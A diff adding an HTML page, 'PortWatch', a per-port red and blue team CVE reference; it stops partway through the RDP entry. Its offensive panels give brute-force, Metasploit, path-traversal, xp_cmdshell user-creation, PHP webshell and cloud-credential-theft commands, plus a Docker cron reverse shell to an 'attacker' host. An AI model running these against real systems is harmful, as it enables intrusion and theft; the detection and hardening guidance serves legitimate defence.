@@ -1,0 +1,648 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PortWatch // CVE Intelligence</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#060809;font-family:'Share Tech Mono',monospace;color:#c9d1d9;font-size:13px;min-height:100vh;padding:20px}
+.container{max-width:900px;margin:0 auto}
+.header{text-align:center;margin-bottom:24px;padding:20px 0}
+.header h1{font-family:'Orbitron',monospace;font-size:22px;color:#63cc22;letter-spacing:4px;margin-bottom:6px}
+.header p{color:#636e7b;font-size:12px;letter-spacing:2px}
+.terminal{background:#0a0c0f;border:1px solid #1e2530;border-radius:8px;overflow:hidden}
+.term-bar{background:#161b22;padding:10px 14px;display:flex;align-items:center;gap:8px;border-bottom:1px solid #1e2530}
+.dot{width:12px;height:12px;border-radius:50%}
+.dot-r{background:#e24b4a}.dot-y{background:#ef9f27}.dot-g{background:#63cc22}
+.term-title{flex:1;text-align:center;font-family:'Orbitron',monospace;font-size:11px;color:#636e7b;letter-spacing:2px}
+.term-body{padding:20px}
+.prompt-line{display:flex;align-items:center;gap:8px;margin-bottom:12px;flex-wrap:wrap}
+.prompt-sym{color:#63cc22;font-size:14px;white-space:nowrap}
+.port-input{background:#0d1117;border:1px solid #1e2530;color:#e6f1fb;font-family:'Share Tech Mono',monospace;font-size:13px;padding:9px 12px;border-radius:4px;flex:1;min-width:200px;outline:none;transition:border-color .2s}
+.port-input:focus{border-color:#63cc22}
+.port-input::placeholder{color:#636e7b}
+.btn{background:transparent;font-family:'Orbitron',monospace;font-size:11px;padding:9px 16px;border-radius:4px;cursor:pointer;letter-spacing:1px;transition:all .2s;white-space:nowrap}
+.btn-green{border:1px solid #63cc22;color:#63cc22}.btn-green:hover{background:#63cc22;color:#0a0c0f}
+.btn-amber{border:1px solid #ef9f27;color:#ef9f27}.btn-amber:hover{background:#ef9f27;color:#0a0c0f}
+.btn-amber:disabled{opacity:.35;cursor:not-allowed;pointer-events:none}
+.btn-muted{border:1px solid #636e7b;color:#636e7b}.btn-muted:hover{background:#636e7b;color:#0a0c0f}
+.tag-row{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px;min-height:10px}
+.port-tag{background:#161b22;border:1px solid #1e2530;color:#ef9f27;font-size:12px;padding:3px 10px;border-radius:3px;display:flex;align-items:center;gap:6px}
+.port-tag button{background:none;border:none;color:#636e7b;cursor:pointer;font-size:15px;line-height:1;padding:0}.port-tag button:hover{color:#e24b4a}
+.status-line{color:#636e7b;font-size:12px;margin-bottom:8px;min-height:18px}
+.results{margin-top:12px;display:flex;flex-direction:column;gap:14px}
+.port-card{border-radius:6px;overflow:hidden;border:1px solid #1e2530}
+.port-header{background:#161b22;padding:10px 14px;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.port-num{font-family:'Orbitron',monospace;font-size:15px;color:#ef9f27;font-weight:700}
+.port-service{color:#636e7b;font-size:12px}
+.sev-badge{margin-left:auto;font-size:11px;padding:2px 9px;border-radius:3px;font-family:'Orbitron',monospace;letter-spacing:1px}
+.sev-critical{background:#3a0808;color:#f09595;border:1px solid #7a2020}
+.sev-high{background:#2a1500;color:#fac775;border:1px solid #633806}
+.sev-medium{background:#1a1200;color:#ef9f27;border:1px solid #412402}
+.sev-low{background:#0d1a0d;color:#9fe1cb;border:1px solid #085041}
+.port-content{padding:14px;background:#0d1117}
+.cve-chips{display:flex;flex-wrap:wrap;gap:4px;margin-bottom:8px}
+.cve-chip{background:#161b22;border:1px solid #1e2530;color:#85b7eb;font-size:11px;padding:2px 7px;border-radius:3px}
+.vuln-summary{color:#8b949e;font-size:12px;margin-bottom:12px;line-height:1.7}
+.tabs{display:flex;gap:0;margin-bottom:10px;border-radius:4px;overflow:hidden;border:1px solid #1e2530}
+.tab{flex:1;padding:8px;text-align:center;cursor:pointer;font-size:11px;letter-spacing:1px;font-family:'Orbitron',monospace;border:none;transition:all .2s}
+.tab-red{background:#1a0808;color:#7a2020}.tab-red.active{background:#120404;color:#e24b4a;border-bottom:2px solid #e24b4a}
+.tab-blue{background:#040d1a;color:#0c447c}.tab-blue.active{background:#020810;color:#378add;border-bottom:2px solid #378add}
+.tab-panel{display:none;font-size:12px;line-height:1.7;padding:12px;border-radius:4px}
+.tab-panel.active{display:block}
+.panel-red{background:#0d0404;border:1px solid #3a0808;color:#f09595}
+.panel-blue{background:#020810;border:1px solid #0c2a50;color:#85b7eb}
+.sec-label{font-family:'Orbitron',monospace;font-size:10px;letter-spacing:2px;margin-bottom:4px;margin-top:10px}
+.label-red{color:#e24b4a}.label-blue{color:#378add}
+pre{white-space:pre-wrap;word-break:break-word;font-family:'Share Tech Mono',monospace;font-size:12px}
+.unknown-card{background:#0d1117;border:1px solid #1e2530;border-radius:6px;padding:12px 14px;color:#636e7b;font-size:12px}
+.footer{text-align:center;margin-top:24px;color:#2a3040;font-size:11px;letter-spacing:1px}
+.disclaimer{background:#0d1117;border:1px solid #2a1500;border-radius:6px;padding:12px 16px;margin-bottom:20px;color:#636e7b;font-size:11px;line-height:1.6}
+.disclaimer span{color:#ef9f27}
+</style>
+</head>
+<body>
+<div class="container">
+
+  <div class="header">
+    <h1>⬡ PORTWATCH</h1>
+    <p>CVE INTELLIGENCE // RED &amp; BLUE TEAM REFERENCE</p>
+  </div>
+
+  <div class="disclaimer">
+    <span>⚠ AUTHORISED USE ONLY</span> — This tool is intended for use on systems you own or have explicit written permission to test. Unauthorised access to computer systems is illegal under the Computer Misuse Act 1990 (UK) and equivalent legislation worldwide. Use responsibly.
+  </div>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <div class="dot dot-r"></div><div class="dot dot-y"></div><div class="dot dot-g"></div>
+      <div class="term-title">PORTWATCH // CVE INTELLIGENCE v2.0</div>
+    </div>
+    <div class="term-body">
+      <div class="prompt-line">
+        <span class="prompt-sym">root@kali:~$</span>
+        <input class="port-input" id="portInput" placeholder="Enter port(s) e.g. 22, 80, 445, 3389 — comma or space separated" />
+        <button class="btn btn-green" id="addBtn">+ ADD</button>
+      </div>
+      <div class="tag-row" id="tagRow"></div>
+      <div class="prompt-line" style="margin-bottom:6px">
+        <button class="btn btn-amber" id="analyseBtn" disabled>▶ RUN ANALYSIS</button>
+        <button class="btn btn-muted" id="clearBtn">CLEAR ALL</button>
+      </div>
+      <div class="status-line" id="statusLine">// Enter open ports discovered during your scan, then run analysis.</div>
+      <div class="results" id="results"></div>
+    </div>
+  </div>
+
+  <div class="footer">PORTWATCH // FOR AUTHORISED SECURITY TESTING ONLY // CVE DATA REFERENCE ONLY — VERIFY AT NVD.NIST.GOV</div>
+</div>
+
+<script>
+const DB = {
+  21:{service:"FTP",severity:"CRITICAL",cves:["CVE-2011-2523","CVE-2015-3306","CVE-2010-4221"],
+    summary:"FTP transmits credentials and data in plaintext. Anonymous login is frequently misconfigured. ProFTPD and vsftpd have known RCE vulnerabilities. FTP bounce attacks can be used for port scanning through the target.",
+    red:{exploit:"1. Check for anonymous FTP login:\n   ftp <target>  →  user: anonymous\n\n2. Brute force credentials:\n   hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://<target>\n\n3. ProFTPD 1.3.3c backdoor:\n   use exploit/unix/ftp/proftpd_133c_backdoor\n\n4. vsftpd 2.3.4 smiley backdoor:\n   use exploit/unix/ftp/vsftpd_234_backdoor\n\n5. FTP bounce scan:\n   nmap -b ftp:<target> <internal_network>",
+      tools:"Metasploit, Hydra, nmap --script ftp-anon,ftp-bounce,ftp-vuln-cve2010-4221",
+      impact:"Full read/write access to FTP root, potential RCE, credential harvest, pivot to internal network via bounce attack"},
+    blue:{detect:"Monitor auth logs /var/log/vsftpd.log for repeated failures.\nAlert on anonymous logins.\nWatch for >10 failed logins/min (brute force indicator).\nIDS: Snort SID 1621 (FTP bounce).\nSIEM: alert on any auth from external IPs outside business hours.",
+      harden:"Disable anonymous login in vsftpd.conf: anonymous_enable=NO\nEnforce SFTP (port 22) — disable plain FTP entirely.\nRestrict to known IPs via firewall.\nChroot users: chroot_local_user=YES\nPatch vsftpd/ProFTPD to latest version.\nSet login attempt limits: max_per_ip=3",
+      mitigate:"Disable FTP service immediately.\nRotate all FTP credentials.\nAudit files for webshells or dropped payloads.\nCheck cron jobs and systemd services for persistence.\nReplace with SFTP (port 22) or FTPS."}},
+
+  22:{service:"SSH",severity:"MEDIUM",cves:["CVE-2023-38408","CVE-2018-15473","CVE-2016-0777","CVE-2023-48795"],
+    summary:"SSH is generally secure but weak configurations, outdated versions, and credential stuffing are common attack vectors. User enumeration, weak keys, and agent forwarding misconfigs are frequently exploited. Terrapin attack (CVE-2023-48795) affects many OpenSSH versions.",
+    red:{exploit:"1. Version/auth method check:\n   nmap --script ssh-auth-methods,ssh2-enum-algos <target>\n   ssh-audit <target>\n\n2. User enumeration (CVE-2018-15473):\n   use auxiliary/scanner/ssh/ssh_enumusers\n\n3. Brute force:\n   hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://<target>\n\n4. Agent forwarding hijack (if ForwardAgent=yes):\n   ls /tmp/ssh-*/  →  SSH_AUTH_SOCK=/tmp/ssh-XXX/agent.XXX ssh user@target\n\n5. Terrapin CVE-2023-48795:\n   terrapin-scanner <target>",
+      tools:"ssh-audit, Hydra, Metasploit ssh_login, nmap --script ssh-brute, Medusa, terrapin-scanner",
+      impact:"Full shell access, lateral movement, credential pivoting, persistent backdoor via authorized_keys"},
+    blue:{detect:"Monitor /var/log/auth.log for failed attempts.\nAlert on >5 failures in 60s (brute force).\nAlert on root login attempts (Event: Accepted publickey for root).\nUse Fail2Ban: maxretry=3 bantime=3600\nWatch for new entries added to ~/.ssh/authorized_keys.",
+      harden:"PermitRootLogin no\nPasswordAuthentication no  (keys only)\nUse Ed25519 keys — avoid RSA <4096\nChange default port (reduces noise)\nAllowUsers admin deploy  (whitelist)\nEnable 2FA: libpam-google-authenticator\nKeep OpenSSH updated — patch CVE-2023-48795",
+      mitigate:"Rotate all SSH keys immediately.\nAudit all ~/.ssh/authorized_keys on all accounts.\nCheck /etc/passwd for new/modified accounts.\nReview cron, systemd for persistence.\nScan for lateral movement using same key material."}},
+
+  23:{service:"Telnet",severity:"CRITICAL",cves:["CVE-2011-4862","CVE-2020-10188"],
+    summary:"Telnet is a critically insecure legacy protocol transmitting all data including passwords in plaintext. Any network observer can capture credentials. It has no encryption, no integrity checking, and should not exist on any modern system.",
+    red:{exploit:"1. Sniff credentials in real time:\n   tcpdump -i eth0 port 23 -A | grep -i 'login\\|password\\|pass'\n\n2. MITM with ARP spoofing:\n   arpspoof -i eth0 -t <victim> <gateway>\n   Wireshark filter: tcp.port==23\n\n3. Brute force:\n   hydra -L users.txt -P pass.txt telnet://<target>\n\n4. CVE-2011-4862 BSD telnetd RCE:\n   use exploit/unix/telnet/telnet_encrypt_keyid",
+      tools:"Wireshark, tcpdump, Hydra, arpspoof, Metasploit, nmap --script telnet-brute,telnet-ntlm-info",
+      impact:"Full plaintext credential capture, remote shell, complete system compromise — trivially achievable on any network segment"},
+    blue:{detect:"Alert on ANY connection to port 23 from external IPs.\nMonitor for Telnet banner grabs (recon indicator).\nIDS: flag all Telnet sessions as critical.",
+      harden:"Disable Telnet immediately:\n  systemctl disable telnet.socket\n  systemctl stop telnet.socket\nRemove telnetd package entirely.\nReplace with SSH. There is no reason to run Telnet on any modern system.",
+      mitigate:"Disable service immediately.\nAssume credentials are compromised — rotate everything.\nCheck for persistence mechanisms.\nAudit what was accessed during any Telnet sessions."}},
+
+  25:{service:"SMTP",severity:"HIGH",cves:["CVE-2020-7247","CVE-2019-10149","CVE-2021-44228"],
+    summary:"SMTP servers are targeted for open relay abuse, user enumeration, and command injection. Exim and Postfix have had critical RCE vulnerabilities. Open relays allow spam campaigns and IP reputation damage.",
+    red:{exploit:"1. Check open relay:\n   swaks --to victim@external.com --from test@test.com --server <target>\n\n2. User enumeration:\n   smtp-user-enum -M VRFY -U users.txt -t <target>\n   smtp-user-enum -M EXPN -U users.txt -t <target>\n\n3. Exim RCE CVE-2019-10149:\n   use exploit/linux/smtp/exim4_string_format\n\n4. OpenSMTPD CVE-2020-7247 (local/remote RCE):\n   Malformed FROM address triggers command injection",
+      tools:"swaks, smtp-user-enum, Metasploit, nmap --script smtp-open-relay,smtp-enum-users,smtp-vuln-cve2010-4344",
+      impact:"Email spoofing, spam relay (causing IP blacklisting), user enumeration for phishing, full RCE on vulnerable Exim/Postfix"},
+    blue:{detect:"Monitor relay attempts from external IPs.\nAlert on VRFY/EXPN command usage.\nWatch for high-volume outbound email.\nSPF/DKIM/DMARC failure logging.\nEnable verbose SMTP logging in Postfix: debug_peer_list=<suspicious_ip>",
+      harden:"Disable open relay: smtpd_relay_restrictions = permit_mynetworks,permit_sasl_authenticated,reject\nDisable VRFY/EXPN: disable_vrfy_command=yes\nImplement SPF, DKIM, DMARC records.\nRequire TLS: smtpd_tls_security_level=encrypt\nPatch Exim/Postfix to latest version.\nRate-limit: smtpd_client_connection_count_limit=10",
+      mitigate:"Block outbound port 25 except from mail server.\nCheck if IP is blacklisted: mxtoolbox.com/blacklists\nAudit sent mail logs for exfiltration.\nRotate SMTP credentials.\nReview mail queue: postqueue -p"}},
+
+  53:{service:"DNS",severity:"MEDIUM",cves:["CVE-2020-1350","CVE-2021-25216","CVE-2023-50387"],
+    summary:"DNS is exploited for zone transfers, cache poisoning, and as a C2 covert channel. SIGRed (CVE-2020-1350) is a critical Windows DNS wormable RCE. Open resolvers enable DDoS amplification attacks.",
+    red:{exploit:"1. Zone transfer (reveals full DNS map):\n   dig axfr @<target> domain.com\n   dnsrecon -d domain.com -t axfr\n\n2. Subdomain enumeration:\n   fierce --domain domain.com\n   dnsenum domain.com\n\n3. CVE-2020-1350 SIGRed (Windows DNS Server):\n   use exploit/windows/dns/cve_2020_1350_sigred\n\n4. DNS tunneling C2:\n   dnscat2 --secret=<key> domain.com  (client)\n   iodine -f <attacker_ip> tunnel.domain.com",
+      tools:"dig, dnsrecon, dnsenum, fierce, dnscat2, iodine, nmap --script dns-zone-transfer,dns-recursion",
+      impact:"Full network map via zone transfer, RCE on Windows DNS (SIGRed), covert C2 channel, cache poisoning for phishing"},
+    blue:{detect:"Alert on AXFR requests from non-authorised secondary IPs.\nMonitor for DNS queries >100 chars (tunneling indicator).\nAlert on high-volume TXT/NULL record queries.\nEnable DNS query logging: querylog yes (BIND)\nHunt for long DNS query chains — IOC for dnscat2/iodine.",
+      harden:"Restrict zone transfers:\n  allow-transfer { <secondary_ip>; };\nDisable recursion on authoritative servers:\n  recursion no;\nPatch Windows DNS immediately for SIGRed (KB4569509).\nBlock outbound DNS except from designated resolvers.\nImplement DNS firewall/RPZ.",
+      mitigate:"Block zone transfer source IP at firewall.\nAudit all DNS records for injected entries.\nCheck for DNS tunneling: analyse query logs for entropy.\nApply CVE-2020-1350 patch — WORMABLE, patch immediately."}},
+
+  80:{service:"HTTP",severity:"HIGH",cves:["CVE-2021-41773","CVE-2017-7679","CVE-2021-42013","CVE-2022-22719"],
+    summary:"HTTP exposes web applications with no transport encryption. Apache path traversal (CVE-2021-41773/42013), directory listing, and outdated CMS vulnerabilities are common. All traffic including session tokens visible in plaintext.",
+    red:{exploit:"1. Directory/file enumeration:\n   gobuster dir -u http://<target> -w /usr/share/wordlists/dirb/common.txt\n   feroxbuster -u http://<target>\n\n2. Apache 2.4.49 path traversal CVE-2021-41773:\n   curl 'http://<target>/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd'\n\n3. Full web vuln scan:\n   nikto -h http://<target>\n\n4. WordPress:\n   wpscan --url http://<target> --enumerate vp,u,tt\n\n5. SQL injection:\n   sqlmap -u 'http://<target>/page?id=1' --dbs",
+      tools:"Nikto, Gobuster, Feroxbuster, Burp Suite, WPScan, SQLmap, Metasploit, nmap --script http-vuln-*,http-enum",
+      impact:"Web app compromise, data exfiltration, credential theft via session hijack, RCE via webshell upload, pivot to backend systems"},
+    blue:{detect:"WAF logging for SQLi patterns (', OR 1=1, UNION SELECT).\nAlert on 4xx rate spikes (scanning indicator).\nMonitor for path traversal strings (%2e%2e, ../).\nLog all requests with full User-Agent and headers.\nWatch for unusual POST to file upload endpoints.",
+      harden:"Force redirect all HTTP → HTTPS.\nKeep Apache/Nginx/IIS patched.\nDisable directory listing: Options -Indexes\nImplement WAF (ModSecurity with OWASP CRS).\nRemove server version banners: ServerTokens Prod\nSet security headers: CSP, HSTS, X-Frame-Options.",
+      mitigate:"Review access logs for exfiltration patterns.\nSearch for webshells:\n  find /var/www -name '*.php' -newer /var/www/html/index.php\nRotate all session secrets and API keys.\nRestore from clean backup if webshell found."}},
+
+  135:{service:"MS-RPC",severity:"HIGH",cves:["CVE-2003-0352","CVE-2017-8461","CVE-2021-26855"],
+    summary:"MS-RPC is the Windows remote procedure call endpoint mapper used by nearly all Windows services. Historically targeted by Blaster worm. Used for lateral movement in enterprise environments via WMI and DCOM.",
+    red:{exploit:"1. Enumerate RPC endpoints:\n   rpcdump.py <target>  (Impacket)\n   nmap --script msrpc-enum <target>\n\n2. WMI lateral movement:\n   wmiexec.py domain/user:password@<target>\n   wmiexec.py -hashes :<NTLM> domain/user@<target>\n\n3. DCOM execution:\n   dcomexec.py domain/user:password@<target>\n\n4. CVE-2003-0352 (legacy — Windows 2000/XP):\n   use exploit/windows/dcerpc/ms03_026_dcom",
+      tools:"Impacket suite (rpcdump, wmiexec, dcomexec), Metasploit, nmap --script msrpc-enum",
+      impact:"Lateral movement across Windows domain, SYSTEM-level execution, domain enumeration, ransomware propagation vector"},
+    blue:{detect:"Alert on external connections to port 135 — should NEVER be internet-facing.\nMonitor WMI activity: Event ID 4624/4625 with LogonType 3.\nWatch for rpcdump enumeration in network logs.\nEnable WMI activity logging.",
+      harden:"Block port 135 at perimeter firewall — no exceptions.\nRestrict with Windows Firewall to domain subnet only.\nDisable unnecessary DCOM services.\nPatch Windows regularly.\nMonitor for lateral movement via WMI using Sysmon Event ID 20.",
+      mitigate:"Isolate affected host from network.\nCheck for lateral movement via WMI: review Event ID 4648.\nReset machine and service account passwords.\nAudit scheduled tasks and services for persistence."}},
+
+  139:{service:"NetBIOS",severity:"HIGH",cves:["CVE-2017-0143","CVE-2017-0145"],
+    summary:"NetBIOS Session Service enables legacy Windows file sharing and is closely tied to SMB. EternalBlue (MS17-010) affects systems using NetBIOS/SMB. Exploited by WannaCry and NotPetya ransomware at massive scale.",
+    red:{exploit:"1. NetBIOS enumeration:\n   nbtscan <target_range>\n   nmap --script nbstat <target>\n\n2. Null session enumeration:\n   smbclient -L //<target>/ -N\n   enum4linux -a <target>\n\n3. EternalBlue MS17-010:\n   nmap --script smb-vuln-ms17-010 <target>\n   use exploit/windows/smb/ms17_010_eternalblue\n\n4. Full SMB enum:\n   smbmap -H <target>",
+      tools:"Metasploit, enum4linux, smbclient, nbtscan, nmap --script smb-vuln-ms17-010,smb-enum-shares",
+      impact:"Full SYSTEM access via EternalBlue, ransomware deployment, domain credential harvest, complete network compromise"},
+    blue:{detect:"Alert on SMB/NetBIOS traffic from external IPs — should be fully blocked.\nIDS rules for EternalBlue: Snort SID 41978.\nMonitor for null session attempts.\nLog all SMB share access: audit object access policy.",
+      harden:"BLOCK ports 135,137,138,139,445 at perimeter — no exceptions.\nApply MS17-010 patch (KB4012212) on ALL Windows systems.\nDisable SMBv1:\n  Set-SmbServerConfiguration -EnableSMB1Protocol $false\nEnable SMB signing:\n  Set-SmbServerConfiguration -RequireSecuritySignature $true",
+      mitigate:"Isolate infected hosts immediately — stop ransomware spread.\nScan entire network with EternalBlue checker.\nRestore from clean offline backup.\nCheck all hosts for lateral movement indicators.\nReset all domain credentials."}},
+
+  443:{service:"HTTPS",severity:"MEDIUM",cves:["CVE-2014-0160","CVE-2022-22720","CVE-2021-41617"],
+    summary:"HTTPS secures transport but web application vulnerabilities remain. Heartbleed (CVE-2014-0160) leaked private keys and session tokens from memory. Weak TLS configs and web app flaws are the primary attack surface.",
+    red:{exploit:"1. TLS configuration assessment:\n   testssl.sh <target>:443\n   sslyze --regular <target>\n\n2. Heartbleed CVE-2014-0160:\n   nmap --script ssl-heartbleed <target>\n   use auxiliary/scanner/ssl/openssl_heartbleed\n\n3. Certificate recon:\n   openssl s_client -connect <target>:443\n   (check SANs for internal hostnames)\n\n4. Web app testing over TLS:\n   Same as port 80 — Burp Suite, Nikto -ssl -h https://<target>",
+      tools:"testssl.sh, sslyze, sslscan, Burp Suite, Nikto, nmap ssl-* scripts, Metasploit",
+      impact:"Memory disclosure via Heartbleed (private keys, session tokens, credentials), web app compromise, session hijacking via weak TLS"},
+    blue:{detect:"Monitor for Heartbleed scan patterns (malformed TLS heartbeat requests).\nAlert on TLS handshake anomalies.\nWAF for web injection attempts.\nCertificate expiry monitoring and alerting.",
+      harden:"TLS 1.2+ only — disable SSLv3, TLS 1.0, TLS 1.1.\nStrong cipher suites only — no RC4, DES, 3DES.\nImplement HSTS: Strict-Transport-Security: max-age=31536000; includeSubDomains\nOCSP stapling.\nKeep OpenSSL patched.",
+      mitigate:"If Heartbleed confirmed:\n1. Take service offline immediately\n2. Patch OpenSSL\n3. Regenerate all TLS certificates and private keys\n4. Revoke old certificate via CA\n5. Rotate all session tokens and user passwords\n6. Notify affected users"}},
+
+  445:{service:"SMB",severity:"CRITICAL",cves:["CVE-2017-0144","CVE-2020-0796","CVE-2021-34527"],
+    summary:"SMB is the most heavily exploited protocol in enterprise environments. EternalBlue (MS17-010) enabled WannaCry and NotPetya. SMBGhost (CVE-2020-0796) is a critical RCE in SMBv3. PrintNightmare (CVE-2021-34527) exploits Print Spooler via SMB.",
+    red:{exploit:"1. Check EternalBlue:\n   nmap --script smb-vuln-ms17-010 <target>\n\n2. EternalBlue exploit (SYSTEM shell):\n   use exploit/windows/smb/ms17_010_eternalblue\n   set RHOSTS <target>\n   set PAYLOAD windows/x64/shell_reverse_tcp\n   run\n\n3. SMBGhost CVE-2020-0796:\n   use exploit/windows/smb/smbghost_dworeg\n\n4. Enumerate shares and permissions:\n   smbmap -H <target>\n   crackmapexec smb <target> -u '' -p ''\n\n5. Pass-the-Hash:\n   crackmapexec smb <target> -u administrator -H <NTLM_hash>",
+      tools:"Metasploit (ms17_010_eternalblue, smbghost), CrackMapExec, smbmap, Impacket, nmap smb-vuln-*, Responder",
+      impact:"SYSTEM-level RCE, ransomware deployment, domain credential harvest via NTLM, complete network worm propagation — WannaCry/NotPetya scale"},
+    blue:{detect:"CRITICAL: Alert on ANY external connection to port 445.\nIDS: Snort SID 41978, 42329 (EternalBlue).\nMonitor for SMBGhost compressed packet patterns.\nAlert on mass file rename/encryption (ransomware IOC).\nUse Microsoft Defender for Identity for NTLM monitoring.",
+      harden:"BLOCK port 445 at perimeter firewall — absolutely non-negotiable.\nPatch MS17-010 (KB4012212) on ALL systems NOW.\nDisable SMBv1:\n  Set-SmbServerConfiguration -EnableSMB1Protocol $false\nEnable SMB signing:\n  Set-SmbServerConfiguration -RequireSecuritySignature $true\nImplement network segmentation — limit lateral SMB movement.",
+      mitigate:"ISOLATE infected hosts from network IMMEDIATELY.\nScan all systems: python3 eternal_check.py <range>\nRestore encrypted files from OFFLINE backup.\nReset all domain credentials — assume full AD compromise.\nDo not reconnect to network until all systems patched.\nEngage incident response team."}},
+
+  1433:{service:"MSSQL",severity:"HIGH",cves:["CVE-2020-0618","CVE-2019-1069","CVE-2022-23170"],
+    summary:"Microsoft SQL Server exposed externally is a critical risk. xp_cmdshell enables OS command execution directly from SQL. Weak SA credentials allow full database and OS compromise. SQL Server Reporting Services has had multiple RCE vulnerabilities.",
+    red:{exploit:"1. Discover and brute force:\n   nmap --script ms-sql-brute,ms-sql-info <target>\n   use auxiliary/scanner/mssql/mssql_login\n\n2. Command execution (if SA/sysadmin):\n   EXEC xp_cmdshell 'whoami'\n   EXEC xp_cmdshell 'net user hacker P@ss123 /add'\n\n3. Enable xp_cmdshell if disabled:\n   EXEC sp_configure 'show advanced options',1; RECONFIGURE;\n   EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;\n\n4. SSRS RCE CVE-2020-0618:\n   use exploit/windows/http/ssrs_navcorrector_viewstate",
+      tools:"Metasploit mssql modules, nmap --script ms-sql-*, Impacket mssqlclient.py, PowerUpSQL, sqlcmd, HeidiSQL",
+      impact:"Full database exfiltration, OS command execution as SQL service account, privilege escalation to SYSTEM, ransomware deployment"},
+    blue:{detect:"NEVER expose port 1433 externally — firewall block.\nMonitor for SA login attempts in SQL Server logs.\nAlert on xp_cmdshell execution — SQL Server Audit.\nWatch for bulk SELECT on sensitive tables.\nEnable SQL Server Audit to Windows Event Log.",
+      harden:"Disable SA account: ALTER LOGIN sa DISABLE;\nOr rename: ALTER LOGIN sa WITH NAME=[sqlsvc];\nDisable xp_cmdshell via Policy-Based Management.\nRun SQL Server as low-privilege service account.\nBlock 1433 externally. Use Windows Auth over SQL Auth.",
+      mitigate:"Change all SQL Server credentials immediately.\nAudit all stored procedures for backdoors.\nCheck OS for persistence planted via xp_cmdshell.\nReview SQL error logs and Windows Event Log for malicious queries.\nAudit data access for exfiltration evidence."}},
+
+  2375:{service:"Docker API",severity:"CRITICAL",cves:["CVE-2019-5736","CVE-2020-15257","CVE-2024-21626"],
+    summary:"Unauthenticated Docker API is one of the most critical cloud misconfigurations. Trivially exploitable to escape to the host OS, deploy cryptominers, or steal cloud metadata credentials. A single curl command grants root on the host.",
+    red:{exploit:"1. Check for unauthenticated API:\n   curl http://<target>:2375/version\n   curl http://<target>:2375/containers/json\n\n2. Mount host filesystem → instant root:\n   docker -H tcp://<target>:2375 run -it -v /:/mnt alpine chroot /mnt sh\n\n3. Steal cloud credentials:\n   curl http://169.254.169.254/latest/meta-data/iam/security-credentials/\n   (run from within mounted container)\n\n4. Deploy persistent backdoor:\n   docker -H tcp://<target>:2375 run -d --restart=always \\\n   -v /:/mnt alpine sh -c 'echo \"* * * * * root bash -i >& /dev/tcp/attacker/4444 0>&1\" >> /mnt/etc/cron.d/back'\n\n5. runc escape CVE-2019-5736:\n   use exploit/linux/local/runc_cve_2019_5736",
+      tools:"docker CLI, curl, Metasploit docker_daemon_tcp, nmap --script docker-version",
+      impact:"INSTANT host OS root access with zero credentials, cryptominer deployment, cloud IAM credential theft, complete infrastructure compromise"},
+    blue:{detect:"CRITICAL: Alert on ANY connection to port 2375 or 2376 from non-authorised IPs.\nMonitor Docker daemon logs: journalctl -u docker\nAlert on new container creation by unexpected processes.\nIf cloud: alert on IMDSv1 metadata API access.",
+      harden:"NEVER expose Docker API without mutual TLS on port 2376.\nBind Docker to socket only: remove -H tcp:// from daemon config.\nUse Docker socket proxy (Tecnativa/docker-socket-proxy).\nRun Docker rootless: dockerd-rootless-setuptool.sh install\nIMDSv2 only in AWS: block IMDSv1.\nImplement seccomp/AppArmor profiles.",
+      mitigate:"Take affected host OFFLINE immediately — assume full host compromise.\nRotate ALL cloud credentials (AWS IAM, GCP SA, Azure SP).\nAudit all running containers for malicious images.\nConduct full cloud account audit for exfiltration.\nCheck for persistent backdoors in cron, systemd."}},
+
+  3306:{service:"MySQL",severity:"HIGH",cves:["CVE-2016-6662","CVE-2020-14812","CVE-2021-2154"],
+    summary:"MySQL exposed externally allows brute force of the root account, SQL injection pivoting, and file read/write via LOAD DATA INFILE. Several RCE vulnerabilities exist in MySQL's authentication and configuration handling.",
+    red:{exploit:"1. Brute force:\n   hydra -L users.txt -P pass.txt mysql://<target>\n   use auxiliary/scanner/mysql/mysql_login\n\n2. File system read (if FILE privilege):\n   SELECT LOAD_FILE('/etc/passwd');\n   SELECT LOAD_FILE('/root/.ssh/id_rsa');\n\n3. Webshell drop (if write access to webroot):\n   SELECT '<?php system($_GET[\"cmd\"]);?>' \n   INTO OUTFILE '/var/www/html/shell.php';\n\n4. CVE-2016-6662 — malicious config injection:\n   Write to my.cnf via SQL if low-priv MySQL user\n\n5. UDF privilege escalation:\n   Compile malicious UDF → execute OS commands as mysql",
+      tools:"Hydra, Metasploit mysql modules, nmap --script mysql-brute,mysql-vuln-*, SQLmap, mysql CLI",
+      impact:"Full database exfiltration, webshell upload via INTO OUTFILE, file system read including SSH keys, OS command execution"},
+    blue:{detect:"Block port 3306 externally — MySQL should never be internet-facing.\nMonitor auth log for failed logins.\nAlert on LOAD_FILE and INTO OUTFILE usage.\nEnable MySQL general query log for high-risk environments:\n  SET GLOBAL general_log = 'ON';",
+      harden:"Bind to localhost:\n  bind-address = 127.0.0.1\nRun mysql_secure_installation — removes anonymous users, test DB.\nRevoke FILE privilege from app accounts.\nUse strong root password + rename root account.\nRevoke SUPER privilege from app accounts.",
+      mitigate:"Change all MySQL credentials immediately.\nAudit databases for schema changes or new accounts.\nSearch for webshells: find /var/www -name '*.php' -newer /etc/mysql/my.cnf\nReview binary logs for malicious query history:\n  mysqlbinlog /var/log/mysql/mysql-bin.000001"}},
+
+  3389:{service:"RDP",severity:"CRITICAL",cves:["CVE-2019-0708","CVE-2019-1182","CVE-2020-0609","CVE-2022-21990"],
+    summary:"RDP exposed to the internet is the #1 ransomware entry vector. BlueKeep (CVE-2019-0708) allows unauthenticated wormable RCE. DejaBlue extends this to newer Windows. Credential stuffing via leaked databases is extremely common.",
